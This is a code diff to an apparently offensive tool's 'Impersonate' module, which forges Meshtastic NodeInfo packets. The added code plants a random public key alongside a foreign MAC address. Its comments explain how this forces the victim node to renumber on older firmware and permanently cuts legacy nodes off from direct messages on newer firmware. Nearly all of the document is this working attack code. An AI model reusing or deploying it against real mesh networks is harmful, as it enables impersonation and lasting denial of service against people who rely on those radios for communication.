@@ -47,12 +47,14 @@ void Impersonate::sendNodeInfoWipe(uint32_t from, uint32_t to, uint8_t chan, con
                                    size_t keyLen) {
   if (!bus_) return;
   // A NodeInfo claiming to BE `from` (ideally the victim's own id) but with a
-  // random foreign macaddr. fw <= 2.7.4: the victim's NodeInfoModule has no
-  // self guard -> updateUser plants the foreign mac in the victim's own
-  // nodedb entry -> next boot, pickNewNodeNum() sees the mac conflict and
-  // renumbers the victim (macaddr-based check, still present at HEAD).
-  // Chain: wipe -> crash vector -> victim reboots into a NEW random id ->
-  // the abandoned old id is claimable (see docs/impersonate.md).
+  // random foreign macaddr AND a random public_key. Two attacks in one packet:
+  //  - fw <= 2.7.4 (the victim's own fw): mac conflict -> forced renumber on
+  //    its next boot (see above).
+  //  - any RECIPIENT fw: the random pubkey plants a key for the victim. On
+  //    >= 2.6.3 the key is PINNED (keyless NodeInfo won't clear it, the real
+  //    key is dropped as mismatch) -> every sender "Use PKI!"s with the
+  //    random key -> a legacy (pre-2.5, no-PKI) victim can never receive DMs
+  //    again — permanent, upgrade-proof DM deafness. (docs/impersonate.md)
   hackmesh_MeshUser user = hackmesh_MeshUser_init_zero;
   snprintf(user.id, sizeof(user.id), "!%08x", from);
   strlcpy(user.long_name, "Meshtastic 0000", sizeof(user.long_name));
@@ -62,6 +64,11 @@ void Impersonate::sendNodeInfoWipe(uint32_t from, uint32_t to, uint8_t chan, con
   memcpy(user.macaddr.bytes, &r1, 4);
   memcpy(user.macaddr.bytes + 4, &r2, 2);  // foreign mac — that's the whole point
   user.hw_model = 43;                      // HELTEC_V3 (real model, else ignored)
+  user.public_key.size = 32;               // random key — the DM-lockout poison
+  for (int i = 0; i < 32; i += 4) {
+    uint32_t r = esp_random();
+    memcpy(user.public_key.bytes + i, &r, 4);
+  }
   uint8_t ub[96];
   pb_ostream_t uos = pb_ostream_from_buffer(ub, sizeof(ub));
   if (!pb_encode(&uos, hackmesh_MeshUser_fields, &user)) return;
